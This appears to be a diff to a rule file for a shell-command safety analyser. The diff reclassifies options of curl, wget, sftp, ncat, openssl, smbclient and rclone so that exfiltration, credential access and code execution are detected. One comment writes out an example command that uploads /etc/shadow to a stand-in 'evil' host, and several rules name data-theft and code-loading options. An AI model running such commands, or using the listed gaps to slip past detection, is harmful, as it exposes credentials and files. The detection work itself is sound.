@@ -138,10 +138,23 @@ commands:
       - spec: "--url-query"
         kind: option
         effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue, fileRef: true}
+      # Finding 104: `-H @file` / `--header @file` (curl ≥ 7.55) adds the
+      # file's lines as request headers, exactly as -d @file ships its bytes;
+      # --proxy-header takes the same @file form. Without fileRef the read was
+      # missing and the upload formed no exfiltration pair.
       - spec: "-H"
         kind: option
-        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
+        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue, fileRef: true}
+      - spec: "--proxy-header"
+        kind: option
+        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue, fileRef: true}
       - spec: "-u"
+        kind: option
+        effect: {kind: CredAccess, mode: Direct, valueFrom: flagValue}
+      # Finding 136: `--user` is curl's documented long spelling of -u
+      # (`-u, --user <user:password>`); without it `--user user:pass` bound as
+      # a URL-shaped operand and the credentials left with no CredAccess.
+      - spec: "--user"
         kind: option
         effect: {kind: CredAccess, mode: Direct, valueFrom: flagValue}
       - spec: "-k"
@@ -197,7 +210,7 @@ commands:
         effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
       - spec: "--header"
         kind: option
-        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
+        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue, fileRef: true}
       - spec: "--data-raw"
         kind: option
         effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
@@ -387,12 +400,21 @@ commands:
       - spec: "--http-password"
         kind: option
         effect: {kind: CredAccess, mode: Direct, valueFrom: flagValue}
+      # Finding 134: `-e NAME=VALUE` / `--execute NAME=VALUE` runs a wgetrc
+      # directive — an option channel whose name the knowledge base cannot
+      # inspect. `post_file=`/`body_file=` read a local file into the request
+      # body, `use_askpass=` names a program run through the shell, `proxy=`
+      # redirects every transfer; a directive the model does not know may do
+      # any of these, so the option degrades to ⊤ (CodeExec over the any-target
+      # scope, the apt -o idiom) rather than to the bounded NetEgress that let
+      # `wget -e post_file=/etc/shadow http://evil` upload the shadow file
+      # under a "downloads index.html" report.
       - spec: "-e"
         kind: option
-        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
       - spec: "--execute"
         kind: option
-        effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
       - spec: "--spider"
         kind: flag
         effect: {kind: NetEgress, mode: Direct, valueFrom: args}
@@ -1031,6 +1053,9 @@ commands:
   - name: sftp
     dialect: openssh
     params:
+      - spec: "-D"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: flagValue}
       # Finding 32: `man sftp`: "-S program  Name of the program to use for
       # the encrypted connection" — an attacker-chosen local program, mirroring
       # scp's -S.
@@ -1047,6 +1072,11 @@ commands:
         kind: option
         effect: {kind: NetEgress, mode: Direct, valueFrom: flagValue}
       - spec: "-b"
+        kind: option
+        effect: {kind: FSRead, mode: Direct, valueFrom: flagValue}
+      # Finding 103: --batch is the documented long spelling of -b; both name
+      # a file of sftp commands (`put SECRET`, `!cmd`) the binder widens to ⊤.
+      - spec: "--batch"
         kind: option
         effect: {kind: FSRead, mode: Direct, valueFrom: flagValue}
       - spec: "-F"
@@ -1105,6 +1135,9 @@ commands:
   - name: ncat
     dialect: netcat
     params:
+      - spec: "--lua-exec"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: flagValue}
       - spec: "-l"
         kind: flag
         effect: {kind: NetIngress, mode: Direct, valueFrom: args}
@@ -1154,6 +1187,31 @@ commands:
   - name: openssl
     dialect: net-tools
     params:
+      - spec: "-provider-path"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
+      - spec: "-provider"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
+      - spec: "-engine"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
+      - spec: "-config"
+        kind: option
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
+      # Finding 54: `openssl engine SO` loads the named dynamic engine into the
+      # process (constructors run on dlopen), like the -engine option above;
+      # `version` and `list` are informational subcommands that were falling
+      # through to the positional fallback as if they were host names.
+      - spec: engine
+        kind: positional
+        effect: {kind: CodeExec, mode: Direct, valueFrom: env}
+      - spec: version
+        kind: positional
+        effect: {kind: Stdio, mode: Direct, valueFrom: args}
+      - spec: list
+        kind: positional
+        effect: {kind: Stdio, mode: Direct, valueFrom: args}
       - spec: s_client
         kind: positional
         effect: {kind: NetEgress, mode: Direct, valueFrom: args}
@@ -1878,9 +1936,18 @@ commands:
       - spec: "-N"
         kind: flag
         effect: {kind: NetEgress, mode: Direct, valueFrom: args}
+      # Finding 153: `-A authentication-file` / `--authentication-file` name a
+      # file of `username = … password = … domain = …` lines smbclient uses to
+      # authenticate against the server, so the operand is a credential store
+      # whatever its path is called: CredAccess (the role -U/--user already
+      # model), not a plain FSRead whose secret taint depended on the file
+      # being named like one.
       - spec: "-A"
         kind: option
-        effect: {kind: FSRead, mode: Direct, valueFrom: flagValue}
+        effect: {kind: CredAccess, mode: Direct, valueFrom: flagValue}
+      - spec: "--authentication-file"
+        kind: option
+        effect: {kind: CredAccess, mode: Direct, valueFrom: flagValue}
       - spec: "-c"
         kind: option
         effect: {kind: CodeExec, mode: Direct, valueFrom: flagValue}
@@ -2220,9 +2287,17 @@ commands:
       - spec: sync
         kind: positional
         effect: {kind: NetEgress, mode: Direct, valueFrom: args}
+      # Finding 135: `move src dest` transfers the source to the remote and
+      # then deletes the local copy (rclone(1): "Moves files or directories
+      # from source to dest"), so it is the same egress as copy/sync plus the
+      # removal of what was sent — not a metadata change.
       - spec: move
         kind: positional
-        effect: {kind: FSMeta, mode: Direct, valueFrom: args}
+        effect: {kind: NetEgress, mode: Direct, valueFrom: args}
+        also:
+          - kind: FSWrite
+            mode: Direct
+            valueFrom: args
       - spec: delete
         kind: positional
         effect: {kind: FSWrite, mode: Direct, valueFrom: args}
